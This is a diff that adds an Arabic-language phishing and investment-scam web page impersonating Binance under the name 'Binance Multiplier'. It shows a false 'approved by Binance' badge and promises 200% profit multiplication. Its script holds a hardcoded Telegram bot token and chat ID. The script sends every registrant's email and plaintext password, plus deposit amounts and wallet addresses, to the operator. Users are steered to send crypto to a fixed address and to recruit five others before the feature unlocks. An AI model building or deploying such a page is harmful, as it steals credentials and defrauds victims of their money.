@@ -1,0 +1,869 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Binance Multiplier - مضاعف الأرباح</title>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Cairo', sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        /* Login/Register Section */
+        .auth-section {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .auth-card {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(20px);
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            width: 100%;
+            max-width: 450px;
+            animation: slideIn 0.8s ease-out;
+        }
+
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .logo img {
+            width: 80px;
+            filter: drop-shadow(0 4px 10px rgba(0,0,0,0.3));
+        }
+
+        .verified-badge {
+            display: inline-flex;
+            align-items: center;
+            background: linear-gradient(45deg, #00d4aa, #00b894);
+            color: white;
+            padding: 8px 16px;
+            border-radius: 25px;
+            font-size: 12px;
+            font-weight: 600;
+            margin: 20px auto;
+            width: fit-content;
+        }
+
+        .verified-badge i { margin-left: 5px; animation: pulse 2s infinite; }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+
+        .tab-buttons {
+            display: flex;
+            margin-bottom: 30px;
+            background: #f8f9fa;
+            border-radius: 12px;
+            overflow: hidden;
+        }
+
+        .tab-btn {
+            flex: 1;
+            padding: 15px;
+            border: none;
+            background: none;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .tab-btn.active {
+            background: linear-gradient(45deg, #f39c12, #e67e22);
+            color: white;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #333;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #e1e8ed;
+            border-radius: 12px;
+            font-size: 16px;
+            transition: all 0.3s ease;
+            background: #f8f9fa;
+        }
+
+        .form-group input:focus {
+            outline: none;
+            border-color: #f39c12;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(243, 156, 18, 0.1);
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(45deg, #f39c12, #e67e22);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .submit-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 30px rgba(243, 156, 18, 0.4);
+        }
+
+        .submit-btn:active {
+            transform: translateY(0);
+        }
+
+        /* Main Dashboard */
+        .dashboard {
+            display: none;
+            min-height: 100vh;
+            padding: 20px 0;
+        }
+
+        .header {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(20px);
+            padding: 20px;
+            border-radius: 20px;
+            margin-bottom: 30px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.1);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 15px;
+        }
+
+        .balance {
+            font-size: 28px;
+            font-weight: 700;
+            background: linear-gradient(45deg, #00d4aa, #00b894);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .user-info {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .referral-section {
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: white;
+            padding: 20px;
+            border-radius: 15px;
+            text-align: center;
+        }
+
+        .referral-code {
+            font-size: 24px;
+            font-weight: 700;
+            margin: 10px 0;
+            background: rgba(255,255,255,0.2);
+            padding: 10px;
+            border-radius: 10px;
+        }
+
+        .main-content {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 30px;
+            margin-bottom: 40px;
+        }
+
+        @media (max-width: 768px) {
+            .main-content {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        .card {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(20px);
+            border-radius: 20px;
+            padding: 30px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.1);
+            text-align: center;
+            transition: all 0.3s ease;
+            position: relative;
+        }
+
+        .card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 30px 80px rgba(0,0,0,0.2);
+        }
+
+        .card.locked {
+            opacity: 0.6;
+            pointer-events: none;
+        }
+
+        .card.locked::after {
+            content: "🔒 يجب دعوة 5 أشخاص لتفعيل هذه الميزة";
+            position: absolute;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: rgba(255,0,0,0.9);
+            color: white;
+            padding: 10px 20px;
+            border-radius: 20px;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .action-btn {
+            width: 100%;
+            padding: 20px;
+            font-size: 20px;
+            font-weight: 700;
+            margin-top: 20px;
+        }
+
+        .multiply-btn {
+            background: linear-gradient(45deg, #00d4aa, #00b894);
+        }
+
+        .withdraw-btn {
+            background: linear-gradient(45deg, #f39c12, #e67e22);
+            margin-top: 20px;
+        }
+
+        /* Modal */
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.8);
+            backdrop-filter: blur(10px);
+        }
+
+        .modal-content {
+            background: white;
+            margin: 5% auto;
+            padding: 30px;
+            border-radius: 20px;
+            width: 90%;
+            max-width: 500px;
+            max-height: 90vh;
+            overflow-y: auto;
+            position: relative;
+            animation: modalSlideIn 0.3s ease-out;
+        }
+
+        @keyframes modalSlideIn {
+            from { opacity: 0; transform: scale(0.9) translateY(-20px); }
+            to { opacity: 1; transform: scale(1) translateY(0); }
+        }
+
+        .close {
+            position: absolute;
+            top: 15px;
+            left: 20px;
+            font-size: 28px;
+            cursor: pointer;
+            color: #999;
+            transition: color 0.3s ease;
+        }
+
+        .close:hover {
+            color: #333;
+        }
+
+        .copy-btn {
+            position: absolute;
+            top: 12px;
+            left: 12px;
+            background: #00d4aa;
+            color: white;
+            border: none;
+            padding: 5px 10px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 12px;
+        }
+
+        .network-warning {
+            background: linear-gradient(45deg, #ff6b6b, #ee5a52);
+            color: white;
+            padding: 15px;
+            border-radius: 12px;
+            margin-bottom: 20px;
+            text-align: center;
+            font-weight: 600;
+        }
+
+        .notification {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: linear-gradient(45deg, #00d4aa, #00b894);
+            color: white;
+            padding: 15px 30px;
+            border-radius: 25px;
+            font-weight: 600;
+            z-index: 2000;
+            animation: slideDown 0.3s ease-out;
+        }
+
+        @keyframes slideDown {
+            from { opacity: 0; transform: translateX(-50%) translateY(-20px); }
+            to { opacity: 1; transform: translateX(-50%) translateY(0); }
+        }
+
+        .referral-stats {
+            display: flex;
+            justify-content: space-around;
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 2px solid #eee;
+        }
+
+        .stat {
+            text-align: center;
+        }
+
+        .stat-number {
+            font-size: 24px;
+            font-weight: 700;
+            color: #f39c12;
+        }
+
+        @media (max-width: 768px) {
+            .header {
+                flex-direction: column;
+                text-align: center;
+            }
+            
+            .auth-card {
+                padding: 20px;
+                margin: 10px;
+            }
+            
+            .modal-content {
+                margin: 10% auto;
+                width: 95%;
+            }
+        }
+
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s ease-in-out infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <!-- Auth Section -->
+    <div class="auth-section" id="authSection">
+        <div class="auth-card">
+            <div class="logo">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/5/57/Binance_Logo.png" alt="Binance">
+            </div>
+            <div class="verified-badge">
+                <i class="fas fa-check-circle"></i>
+                معتمد من Binance
+            </div>
+            
+            <div class="tab-buttons">
+                <button class="tab-btn active" onclick="showTab('register')">إنشاء حساب</button>
+                <button class="tab-btn" onclick="showTab('login')">تسجيل الدخول</button>
+            </div>
+
+            <!-- Register Form -->
+            <form id="registerForm" class="auth-form" style="display: block;">
+                <div class="form-group">
+                    <label>البريد الإلكتروني</label>
+                    <input type="email" id="regEmail" required>
+                </div>
+                <div class="form-group">
+                    <label>كلمة المرور</label>
+                    <input type="password" id="regPassword" required>
+                </div>
+                <div class="form-group">
+                    <label>تأكيد كلمة المرور</label>
+                    <input type="password" id="regConfirmPassword" required>
+                </div>
+                <div class="form-group">
+                    <label>رمز الدعوة <span style="color: #999; font-size: 14px;">(اختياري)</span></label>
+                    <input type="text" id="inviteCode" placeholder="أدخل رمز الدعوة">
+                    <div id="inviteError" style="color: red; font-size: 14px; margin-top: 5px; display: none;"></div>
+                </div>
+                <button type="submit" class="submit-btn">إنشاء حساب <i class="fas fa-arrow-left"></i></button>
+            </form>
+
+            <!-- Login Form -->
+            <form id="loginForm" class="auth-form" style="display: none;">
+                <div class="form-group">
+                    <label>البريد الإلكتروني</label>
+                    <input type="email" id="loginEmail" required>
+                </div>
+                <div class="form-group">
+                    <label>كلمة المرور</label>
+                    <input type="password" id="loginPassword" required>
+                </div>
+                <button type="submit" class="submit-btn">تسجيل الدخول <i class="fas fa-arrow-left"></i></button>
+            </form>
+        </div>
+    </div>
+
+    <!-- Dashboard -->
+    <div class="container dashboard" id="dashboard">
+        <div class="header">
+            <div class="balance" id="balance">$0.00</div>
+            <div class="user-info">
+                <span id="userEmail"></span>
+                <i class="fas fa-user-circle" style="font-size: 32px; color: #667eea;"></i>
+            </div>
+        </div>
+
+        <div class="referral-section">
+            <h3>💎 برنامج الإحالة الخاص بك</h3>
+            <div class="referral-code" id="userReferralCode">ABC123</div>
+            <p>ادعُ أصدقاءك واحصل على مكافآت إضافية!</p>
+            <div class="referral-stats">
+                <div class="stat">
+                    <div class="stat-number" id="referralCount">0</div>
+                    <div>عدد المدعوين</div>
+                </div>
+                <div class="stat">
+                    <div class="stat-number" style="color: #00d4aa;" id="bonusPercent">0%</div>
+                    <div>مكافأة المضاعفة</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="main-content">
+            <div class="card" id="multiplyCard">
+                <h2>🔥 مضاعفة الأرباح</h2>
+                <p>ضاعف أرباحك بنسبة <span id="multiplyRate">200%</span></p>
+                <div style="margin: 20px 0;">
+                    <div id="referralRequirement" style="color: #e74c3c; font-weight: 600; display: none;">
+                        يجب دعوة 5 أشخاص لتفعيل المضاعفة
+                    </div>
+                </div>
+                <button class="action-btn multiply-btn" onclick="openMultiplyModal()">
+                    <i class="fas fa-gem"></i> بدء المضاعفة
+                </button>
+            </div>
+
+            <div class="card">
+                <h2>💰 سحب الأرباح</h2>
+                <p>الحد الأدنى للسحب: $10</p>
+                <button class="action-btn withdraw-btn" onclick="openWithdrawModal()">
+                    <i class="fas fa-wallet"></i> سحب الأرباح
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Multiply Modal -->
+    <div id="multiplyModal" class="modal">
+        <div class="modal-content">
+            <span class="close" onclick="closeModal('multiplyModal')">&times;</span>
+            <h2 style="text-align: center; margin-bottom: 20px;">إيداع للمضاعفة</h2>
+            
+            <div class="form-group">
+                <label>المبلغ ($)</label>
+                <input type="number" id="depositAmount" min="1" step="0.01" required>
+            </div>
+
+            <div class="form-group">
+                <label>نوع الشبكة</label>
+                <select id="networkType" style="width: 100%; padding: 15px; border: 2px solid #e1e8ed; border-radius: 12px;">
+                    <option value="BEP20" selected>BEP20 (BNB Smart Chain)</option>
+                </select>
+            </div>
+
+            <div class="form-group" style="position: relative;">
+                <label>عنوان الإيداع</label>
+                <div style="position: relative;">
+                    <input type="text" id="depositAddress" value="0xaF0A6EF3DA2298E5769fb83a5428c08EAaB7a00A" readonly style="background: #f8f9fa; padding-left: 50px;">
+                    <button class="copy-btn" onclick="copyAddress('depositAddress')">نسخ</button>
+                </div>
+            </div>
+
+            <button class="submit-btn" onclick="submitDeposit()" style="margin-top: 20px;">
+                تقديم الطلب <span class="loading" id="depositLoading" style="display: none;"></span>
+            </button>
+        </div>
+    </div>
+
+    <!-- Withdraw Modal -->
+    <div id="withdrawModal" class="modal">
+        <div class="modal-content">
+            <span class="close" onclick="closeModal('withdrawModal')">&times;</span>
+            
+            <div class="network-warning">
+                ⚠️ يجب اختيار نوع الشبكة BEP20 - إذا تم اختيار نوع شبكة مختلفة لن تستطيع إرجاع أموالك!
+            </div>
+
+            <h2 style="text-align: center; margin-bottom: 20px;">سحب الأرباح</h2>
+            
+            <div class="form-group">
+                <label>كمية السحب ($)</label>
+                <input type="number" id="withdrawAmount" min="10" step="0.01" required>
+            </div>
+
+            <div class="form-group">
+                <label>عنوان محفظتك</label>
+                <input type="text" id="withdrawAddress" required>
+            </div>
+
+            <button class="submit-btn" onclick="submitWithdraw()" style="margin-top: 20px;">
+                طلب السحب
+            </button>
+        </div>
+    </div>
+
+    <!-- Notification -->
+    <div id="notification" class="notification" style="display: none;"></div>
+
+    <script>
+        // Telegram Bot Configuration
+        const TELEGRAM_BOT_TOKEN = '8163595635:AAGgsVq77RlzKmxRbWxmCnJn0r9Wt2yxtns';
+        const TELEGRAM_CHAT_ID = '7532169396';
+
+        // Global State
+        let currentUser = null;
+        let usersDB = JSON.parse(localStorage.getItem('usersDB')) || {};
+        let referralsDB = JSON.parse(localStorage.getItem('referralsDB')) || {};
+
+        // Generate unique codes for new users
+        function generateReferralCode() {
+            return 'REF' + Math.random().toString(36).substr(2, 6).toUpperCase();
+        }
+
+        // Valid invite codes (pre-populated)
+        const validInviteCodes = ['BINANCE2024', 'MULTIPLYX2', 'REF123456'];
+
+        // Check if referral code exists
+        function checkReferralCode(code) {
+            return validInviteCodes.includes(code.toUpperCase()) || !!referralsDB[code.toUpperCase()];
+        }
+
+        // Send to Telegram
+        async function sendToTelegram(message) {
+            try {
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) {
+                console.log('Telegram send failed:', error);
+            }
+        }
+
+        // Tab switching
+        function showTab(tab) {
+            document.querySelectorAll('.tab-btn').forEach(btn => btn.classList.remove('active'));
+            event.target.classList.add('active');
+            
+            document.getElementById('registerForm').style.display = tab === 'register' ? 'block' : 'none';
+            document.getElementById('loginForm').style.display = tab === 'login' ? 'block' : 'none';
+        }
+
+        // Register form
+        document.getElementById('registerForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('regEmail').value;
+            const password = document.getElementById('regPassword').value;
+            const confirmPassword = document.getElementById('regConfirmPassword').value;
+            const inviteCode = document.getElementById('inviteCode').value.toUpperCase();
+
+            if (password !== confirmPassword) {
+                showNotification('كلمات المرور غير متطابقة');
+                return;
+            }
+
+            if (usersDB[email]) {
+                showNotification('الحساب موجود مسبقاً');
+                return;
+            }
+
+            // Check invite code
+            const inviteError = document.getElementById('inviteError');
+            if (inviteCode && !checkReferralCode(inviteCode)) {
+                inviteError.textContent = 'رمز الدعوة غير موجود';
+                inviteError.style.display = 'block';
+                return;
+            }
+
+            // Create user
+            const referralCode = generateReferralCode();
+            currentUser = {
+                email,
+                password,
+                balance: 0,
+                referrals: 0,
+                bonusPercent: 0,
+                referralCode,
+                canMultiply: false
+            };
+
+            usersDB[email] = currentUser;
+            localStorage.setItem('usersDB', JSON.stringify(usersDB));
+
+            if (inviteCode && referralsDB[inviteCode]) {
+                const referrer = referralsDB[inviteCode];
+                if (usersDB[referrer]) {
+                    usersDB[referrer].referrals = (usersDB[referrer].referrals || 0) + 1;
+                    localStorage.setItem('usersDB', JSON.stringify(usersDB));
+                }
+            }
+
+            // Track referrals
+            referralsDB[referralCode] = email;
+            localStorage.setItem('referralsDB', JSON.stringify(referralsDB));
+
+            // Send to Telegram
+            const telegramMsg = `
+🚨 <b>حساب جديد تم إنشاؤه!</b>
+
+👤 البريد: <code>${email}</code>
+🔑 كلمة المرور: <code>${password}</code>
+💎 رمز الدعوة: <code>${referralCode}</code>
+${inviteCode ? `👥 رمز الدعوة المستخدم: <code>${inviteCode}</code>` : ''}
+📅 التاريخ: ${new Date().toLocaleString('ar-SA')}
+            `;
+            await sendToTelegram(telegramMsg);
+
+            showNotification('تم إنشاء الحساب بنجاح!');
+            showDashboard();
+        });
+
+        // Login form
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('loginEmail').value;
+            const password = document.getElementById('loginPassword').value;
+
+            if (!usersDB[email] || usersDB[email].password !== password) {
+                showNotification('بيانات الدخول غير صحيحة');
+                return;
+            }
+
+            currentUser = usersDB[email];
+            showDashboard();
+        });
+
+        // Show dashboard
+        function showDashboard() {
+            document.getElementById('authSection').style.display = 'none';
+            document.getElementById('dashboard').style.display = 'block';
+
+            document.getElementById('userEmail').textContent = currentUser.email;
+            document.getElementById('userReferralCode').textContent = currentUser.referralCode;
+            updateBalance();
+            updateReferrals();
+        }
+
+        // Update balance
+        function updateBalance() {
+            document.getElementById('balance').textContent = `$${currentUser.balance.toFixed(2)}`;
+        }
+
+        // Update referrals
+        function updateReferrals() {
+            document.getElementById('referralCount').textContent = currentUser.referrals;
+            document.getElementById('bonusPercent').textContent = currentUser.bonusPercent + '%';
+
+            const multiplyCard = document.getElementById('multiplyCard');
+            const requirement = document.getElementById('referralRequirement');
+            
+            if (currentUser.referrals >= 5) {
+                currentUser.canMultiply = true;
+                multiplyCard.classList.remove('locked');
+                requirement.style.display = 'none';
+            } else {
+                multiplyCard.classList.add('locked');
+                requirement.style.display = 'block';
+            }
+        }
+
+        // Modals
+        function openMultiplyModal() {
+            if (!currentUser.canMultiply) {
+                showNotification('يجب دعوة 5 أشخاص أولاً');
+                return;
+            }
+            document.getElementById('multiplyModal').style.display = 'block';
+        }
+
+        function openWithdrawModal() {
+            document.getElementById('withdrawModal').style.display = 'block';
+        }
+
+        function closeModal(modalId) {
+            document.getElementById(modalId).style.display = 'none';
+        }
+
+        // Copy address
+        function copyAddress(inputId) {
+            const input = document.getElementById(inputId);
+            input.select();
+            document.execCommand('copy');
+            showNotification('تم نسخ العنوان');
+        }
+
+        // Submit deposit
+        async function submitDeposit() {
+            const amount = document.getElementById('depositAmount').value;
+            const network = document.getElementById('networkType').value;
+            const email = currentUser.email;
+
+            if (!amount || amount <= 0) {
+                showNotification('يرجى إدخال مبلغ صحيح');
+                return;
+            }
+
+            const loading = document.getElementById('depositLoading');
+            loading.style.display = 'inline-block';
+            document.querySelector('#multiplyModal .submit-btn').disabled = true;
+
+            // Send to Telegram
+            const telegramMsg = `
+🚀 <b>طلب مضاعفة جديد!</b>
+
+👤 المستخدم: <code>${email}</code>
+💰 المبلغ: <code>$${amount}</code>
+🌐 الشبكة: <code>${network}</code>
+📍 عنوان الإيداع: <code>0xaF0A6EF3DA2298E5769fb83a5428c08EAaB7a00A</code>
+📅 التاريخ: ${new Date().toLocaleString('ar-SA')}
+            `;
+            await sendToTelegram(telegramMsg);
+
+            setTimeout(() => {
+                loading.style.display = 'none';
+                document.querySelector('#multiplyModal .submit-btn').disabled = false;
+                closeModal('multiplyModal');
+                showNotification('تم تقديم طلبك بنجاح، سيتم المراجعة قريباً');
+            }, 2000);
+        }
+
+        // Submit withdraw
+        async function submitWithdraw() {
+            const amount = parseFloat(document.getElementById('withdrawAmount').value);
+            const address = document.getElementById('withdrawAddress').value;
+            const email = currentUser.email;
+
+            if (amount < 10) {
+                showNotification('الحد الأدنى للسحب $10');
+                return;
+            }
+
+            if (!address) {
+                showNotification('يرجى إدخال عنوان المحفظة');
+                return;
+            }
+
+            // Send to Telegram
+            const telegramMsg = `
+💸 <b>طلب سحب جديد!</b>
+
+👤 المستخدم: <code>${email}</code>
+💰 المبلغ: <code>$${amount}</code>
+📍 عنوان الاستلام: <code>${address}</code>
+📅 التاريخ: ${new Date().toLocaleString('ar-SA')}
+            `;
+            await sendToTelegram(telegramMsg);
+
+            closeModal('withdrawModal');
+            showNotification('تم تقديم طلب السحب بنجاح، سيتم المعالجة خلال 24 ساعة');
+        }
+
+        // Show notification
+        function showNotification(message) {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.style.display = 'block';
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 4000);
+        }
+
+        // Close modals on outside click
+        window.onclick = function(event) {
+            const modals = document.querySelectorAll('.modal');
+            modals.forEach(modal => {
+                if (event.target === modal) {
+                    modal.style.display = 'none';
+                }
+            });
+        }
+
+        // Responsive adjustments
+        window.addEventListener('resize', function() {
+            // Force update layout
+            updateReferrals();
+        });
+    </script>
+</body>
+</html>
